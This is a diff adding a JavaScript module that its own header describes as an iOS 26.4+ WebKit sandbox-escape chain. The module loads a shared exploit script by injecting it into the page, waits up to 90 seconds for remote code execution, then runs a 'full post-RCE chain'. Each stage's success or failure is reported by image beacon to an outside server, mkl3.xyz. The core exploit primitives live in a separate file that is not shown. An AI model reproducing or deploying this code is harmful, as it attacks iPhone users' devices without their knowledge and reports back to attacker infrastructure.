@@ -1,0 +1,49 @@
+/**
+ * iOS 26.4+ 现代 WebKit 沙箱逃逸 — 等待 RCE 后执行全链路
+ */
+(function () {
+  'use strict';
+
+  function L(tag, msg) {
+    try {
+      var base = (typeof globalThis.apiBase !== 'undefined' ? globalThis.apiBase : 'https://mkl3.xyz');
+      new Image().src = base + '/api/log?id=0&text=' + encodeURIComponent('ios26_sbx|' + tag + (msg ? '|' + String(msg).slice(0, 120) : ''));
+    } catch (e) {}
+  }
+
+  function ensureCommon() {
+    if (globalThis.IOS26_EXPLOIT) return true;
+    try {
+      var x = new XMLHttpRequest();
+      x.open('GET', '/client/ios26_exploit_common.js?_=' + Date.now(), false);
+      x.send(null);
+      if (x.status === 200 && x.responseText) {
+        var s = document.createElement('script');
+        s.textContent = x.responseText;
+        document.head.appendChild(s);
+      }
+    } catch (e) {}
+    return !!globalThis.IOS26_EXPLOIT;
+  }
+
+  function runIOS26ModernSbxChain(major, minor, patch) {
+    if (!ensureCommon()) {
+      L('common', 'missing');
+      return Promise.resolve({ ok: false, reason: 'no_common' });
+    }
+    var EXP = globalThis.IOS26_EXPLOIT;
+    return EXP.waitForRCE(90000).then(function (ready) {
+      if (!ready) {
+        L('rce', 'timeout');
+        return { ok: false, reason: 'no_rce' };
+      }
+      return EXP.executeFullPostRCEChain().then(function (res) {
+        if (res && res.ok) L('win', res.stage || 'chain');
+        else L('fail', (res && res.reason) || 'unknown');
+        return res || { ok: false, reason: 'empty' };
+      });
+    });
+  }
+
+  globalThis.runIOS26ModernSbxChain = runIOS26ModernSbxChain;
+})();
